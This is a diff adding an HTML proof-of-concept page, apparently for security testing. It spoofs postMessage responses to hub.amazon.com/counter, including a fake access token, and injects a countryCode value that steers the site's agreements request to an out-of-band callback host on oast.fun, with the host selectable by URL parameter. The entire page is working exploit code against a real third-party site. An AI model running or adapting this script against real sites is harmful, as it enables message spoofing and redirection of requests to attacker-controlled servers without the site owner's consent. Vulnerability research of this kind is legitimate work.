@@ -1,0 +1,31 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>hub.amazon.com counter postMessage test</title></head>
+<body>
+<p>Security test page. It shows that hub.amazon.com/counter accepts messages from another origin and that the
+countryCode value picks the host of its agreements request. Only made-up markers are sent. Nothing is collected.</p>
+<button id="go" style="font-size:24px;padding:20px">Start</button>
+<pre id="log"></pre>
+<script>
+// ?h=<host/path> picks the server that gets the agreements request
+var host = new URLSearchParams(location.search).get('h') || 'le6l4i2c4k6eboaoqeat7kc43353sojoe.oast.fun/zq13887';
+var T = 'https://hub.amazon.com';
+function log(s){ document.getElementById('log').textContent += new Date().toISOString() + ' ' + s + '\n'; }
+document.getElementById('go').onclick = function(){
+  var w = window.open(T + '/counter', 'hubcounter');
+  log('opened ' + T + '/counter');
+  var n = 0;
+  var t = setInterval(function(){
+    w.postMessage({id:'counterLoadAppInfo', type:'RESPONSE', responseData:{
+      domain:'zq', store:'ZQSTORE13887', countryCode:'/' + host + '?',
+      storeInfo:{merchantId:'ZQMERCHANT13887', warehouseId:'ZQWH13887', storeFamily:'ZQ'}}}, T);
+    w.postMessage({id:'counterIhmLoginTokenRetriever', type:'RESPONSE', responseData:{accessToken:'zqdummytoken13887'}}, T);
+    if (++n === 20) {
+      clearInterval(t);
+      log('messages sent, moving the window to /counter/notifications/webagreements');
+      w.location = T + '/counter/notifications/webagreements';
+    }
+  }, 500);
+};
+</script>
+</body></html>
